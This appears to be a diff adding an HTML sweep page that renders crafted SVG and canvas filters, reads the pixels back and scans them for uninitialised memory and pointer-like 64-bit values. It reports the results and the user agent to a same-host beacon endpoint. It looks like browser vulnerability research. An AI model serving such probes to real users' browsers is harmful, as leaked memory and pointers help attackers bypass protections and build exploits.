@@ -1,0 +1,116 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<title>V965A SVG filter scratch/uninit read sweep (A)</title>
+</head><body>
+<pre id="out">V965A - SVG/Canvas filter uninit-read sweep (A). Cases distinct from V956B: feTurbulence, feConvolveMatrix edgeMode, feMorphology, feGaussianBlur, feDisplacementMap/missing in2, feOffset/missing in, CSS filter path. Samples getImageData for unexpected/variable bytes and pointer-like 64-bit candidates. Step-beaconed; no intentional crash.</pre>
+<canvas id="cv" width="64" height="64" style="position:absolute;left:-9999px"></canvas>
+<script>
+(function(){
+  'use strict';
+  var out=document.getElementById('out'), cv=document.getElementById('cv');
+  var ctx=null; try{ ctx=cv.getContext('2d',{willReadFrequently:true}); }catch(e){ try{ ctx=cv.getContext('2d'); }catch(e2){} }
+  function say(s){ try{ out.textContent+='\n'+s; }catch(e){} }
+  var run="r"+Date.now().toString(36)+"-"+Math.random().toString(36).slice(2,8);
+  var hits=0;
+  function bks(stage,body){ var msg=String(body==null?'':body).slice(0,900);
+    try{ var x=new XMLHttpRequest(); x.open('POST','/beacon/V965A-'+stage+'/'+run,false);
+      x.setRequestHeader('Content-Type','text/plain;charset=utf-8'); x.send(msg);}catch(e){}
+    say(stage+': '+msg);
+  }
+  function err(e){ return (e&&e.name)?(e.name+'|'+String(e.message||'').slice(0,160)):String(e); }
+  function hexSample(u8,n){ n=n||16; var a=[]; for(var i=0;i<Math.min(n,u8.length);i++){ var b=u8[i]; a.push((b<16?'0':'')+b.toString(16)); } return a.join(''); }
+  function analyze(u8, expectedFn){
+    var nz=0, unexp=0, seen={}, vary=0, first=-1;
+    var dv=new DataView(u8.buffer,u8.byteOffset,u8.byteLength);
+    var ptrCands=[];
+    for(var i=0;i<u8.length;i++){
+      var v=u8[i]; if(v) nz++;
+      if(!expectedFn(i,v)) { unexp++; if(first<0) first=i; }
+      if(i<4096) seen[v]=1;
+    }
+    for(var k in seen) vary++;
+    // sample 64-bit words for pointer-like values (userspace-ish range heuristic, nonzero high variety)
+    var step=Math.max(8, Math.floor((u8.length-8)/32));
+    for(var p=0;p+8<=u8.length;p+=step){
+      try{
+        var lo=dv.getUint32(p,true), hi=dv.getUint32(p,true);
+        var lo2=dv.getUint32(p,true), hi2=dv.getUint32(p+4,true);
+        // heuristic: nonzero, not all-same-byte pattern, hi small-ish for 48-bit canonical user
+        if((lo2|hi2)!==0 && hi2>=0 && hi2<=0x00007fff){
+          if(!(lo2===0xc0c0c0c0 && hi2===0xc0c0c0c0)) ptrCands.push((hi2>>>0).toString(16)+':'+(lo2>>>0).toString(16));
+        }
+      }catch(e){}
+    }
+    return {nz:nz,unexp:unexp,vary:vary,first:first,sample:hexSample(u8,24),ptr:ptrCands.slice(0,4).join(',')};
+  }
+  function svgToImg(svgStr, w, h, cb){
+    var img=new Image();
+    img.onload=function(){ cb(null,img); };
+    img.onerror=function(e){ cb(e||'err'); };
+    try{ img.src='data:image/svg+xml;charset=utf-8,'+encodeURIComponent(svgStr); }catch(e){ cb(e); }
+  }
+  function testCase(id, svg, w, h, expectedFn, note){
+    bks(id+'-PRE', note||id);
+    svgToImg(svg,w||64,h||64,function(e,img){
+      try{
+        if(e){ bks(id+'-ERR','load:'+err(e)); bks(id+'-DONE','err'); return; }
+        ctx.clearRect(0,0,cv.width,cv.height);
+        ctx.drawImage(img,0,0);
+        var d=ctx.getImageData(0,0,cv.width,cv.height).data;
+        var a=analyze(d, expectedFn||function(){return true;});
+        var body='nz='+a.nz+',unexp='+a.unexp+',vary='+a.vary+',first='+a.first+',hex='+a.sample+(a.ptr?(',ptr='+a.ptr):'');
+        if(a.unexp>0 || a.vary>32) { hits++; bks(id+'-HIT',body); } else { bks(id+'-OK',body); }
+      }catch(ex){ bks(id+'-THROW',err(ex)); }
+      bks(id+'-DONE','ok');
+      next();
+    });
+  }
+
+  bks('L','loaded; ctx='+!!ctx+' ua='+navigator.userAgent);
+  if(!ctx){ bks('DONE','no-2d-ctx'); return; }
+
+  var cases=[];
+  // F1: feTurbulence (generator, scratch buffers) - expect varied pixels; look for abnormal OOB-ish? mainly baseline + vary
+  cases.push(function(){ testCase('F1-TURB','<svg xmlns="http://www.w3.org/2000/svg" width="64" height="64"><filter id="f"><feTurbulence type="fractalNoise" baseFrequency="0.9" numOctaves="4" seed="2"/></filter><rect width="64" height="64" filter="url(#f)"/></svg>',64,64,function(){return true;},'feTurbulence fractalNoise'); });
+  // F2: feConvolveMatrix edgeMode=duplicate with small source region (edge/padding)
+  cases.push(function(){ testCase('F2-CONV','<svg xmlns="http://www.w3.org/2000/svg" width="64" height="64"><defs><filter id="f" x="0" y="0" width="100%" height="100%"><feConvolveMatrix in="SourceGraphic" order="5" kernelMatrix="0 0 0 0 0 0 1 1 1 0 0 1 1 1 0 0 1 1 1 0 0 0 0 0 0" edgeMode="duplicate"/></filter></defs><rect x="2" y="2" width="20" height="20" fill="rgb(10,20,30)" filter="url(#f)"/></svg>',64,64,function(i,v){return true;},'feConvolveMatrix duplicate edge'); });
+  // F3: feMorphology dilate/erode (scratch) + missing? dilate on small shape
+  cases.push(function(){ testCase('F3-MORPH','<svg xmlns="http://www.w3.org/2000/svg" width="64" height="64"><filter id="f"><feMorphology operator="dilate" radius="7"/></filter><rect x="28" y="28" width="8" height="8" fill="white" filter="url(#f)"/></svg>',64,64,function(){return true;},'feMorphology dilate r=7'); });
+  // F4: feGaussianBlur large sigma (big kernel/scratch)
+  cases.push(function(){ testCase('F4-BLUR','<svg xmlns="http://www.w3.org/2000/svg" width="64" height="64"><filter id="f"><feGaussianBlur stdDeviation="12"/></filter><rect x="20" y="20" width="24" height="24" fill="rgb(200,10,10)" filter="url(#f)"/></svg>',64,64,function(){return true;},'feGaussianBlur sd=12'); });
+  // F5: feDisplacementMap with in2 referencing missing (common trigger area)
+  cases.push(function(){ testCase('F5-DISP','<svg xmlns="http://www.w3.org/2000/svg" width="64" height="64"><filter id="f"><feDisplacementMap in="SourceGraphic" in2="MISSING" scale="30" xChannelSelector="R" yChannelSelector="G"/></filter><rect width="64" height="64" fill="rgb(0,128,255)" filter="url(#f)"/></svg>',64,64,function(){return true;},'feDisplacementMap in2 missing'); });
+  // F6: feOffset with in missing (primitive on missing input)
+  cases.push(function(){ testCase('F6-OFF','<svg xmlns="http://www.w3.org/2000/svg" width="64" height="64"><filter id="f"><feOffset in="MISSING" dx="5" dy="5"/></filter><rect width="64" height="64" fill="rgb(50,200,50)" filter="url(#f)"/></svg>',64,64,function(i,v){ /* expect mostly transparent/empty over source? flag variation */ return true;},'feOffset in missing'); });
+  // F7: feComposite in2 missing operator=arithmetic
+  cases.push(function(){ testCase('F7-COMP','<svg xmlns="http://www.w3.org/2000/svg" width="64" height="64"><filter id="f"><feComposite in="SourceGraphic" in2="MISSING" operator="arithmetic" k1="0" k2="1" k3="1" k4="0"/></filter><rect width="64" height="64" fill="rgb(100,100,10)" filter="url(#f)"/></svg>',64,64,function(){return true;},'feComposite arithmetic in2 missing'); });
+  // F8: CSS filter on canvas drawImage source (different path) - draw colored rect then apply? drawImage of filtered element is limited; use svg img with no internal filter but apply canvas filter
+  cases.push(function(){
+    bks('F8-CSSF-PRE','canvas filter blur() path');
+    try{
+      ctx.clearRect(0,0,64,64);
+      ctx.fillStyle='rgb(180,40,120)'; ctx.fillRect(10,10,44,44);
+      if(typeof ctx.filter==='string'){
+        ctx.filter='blur(4px)';
+        ctx.drawImage(cv,0,0);
+        ctx.filter='none';
+        var d=ctx.getImageData(0,0,64,64).data;
+        var a=analyze(d,function(){return true;});
+        var body='nz='+a.nz+',unexp='+a.unexp+',vary='+a.vary+',hex='+a.sample+(a.ptr?(',ptr='+a.ptr):'');
+        if(a.vary>40) { hits++; bks('F8-CSSF-HIT',body); } else bks('F8-CSSF-OK',body);
+      } else bks('F8-CSSF-SKIP','no ctx.filter');
+    }catch(e){ bks('F8-CSSF-THROW',err(e)); }
+    bks('F8-CSSF-DONE','ok'); next();
+  });
+  // F9: feTurbulence into feDisplacementMap (chained, larger scratch) - run twice compare sample for variability
+  var f9a=null;
+  cases.push(function(){ testCase('F9-CHAIN1','<svg xmlns="http://www.w3.org/2000/svg" width="64" height="64"><filter id="f"><feTurbulence type="turbulence" baseFrequency="0.05" numOctaves="2" result="t"/><feDisplacementMap in="SourceGraphic" in2="t" scale="20"/></filter><rect width="64" height="64" fill="rgb(30,80,200)" filter="url(#f)"/></svg>',64,64,function(){return true;},'chained turb+disp run1'); });
+  cases.push(function(){ testCase('F9-CHAIN2','<svg xmlns="http://www.w3.org/2000/svg" width="64" height="64"><filter id="f"><feTurbulence type="turbulence" baseFrequency="0.05" numOctaves="2" seed="99" result="t"/><feDisplacementMap in="SourceGraphic" in2="t" scale="20"/></filter><rect width="64" height="64" fill="rgb(30,80,200)" filter="url(#f)"/></svg>',64,64,function(){return true;},'chained turb+disp run2 seed99'); });
+
+  var idx=0;
+  function next(){ try{ if(idx<cases.length) { var fn=cases[idx++]; fn(); } else { bks('DONE','cases='+cases.length+',hits='+hits); } }catch(e){ bks('DONE','next-err:'+err(e)); } }
+  next();
+})();
+</script></body></html>
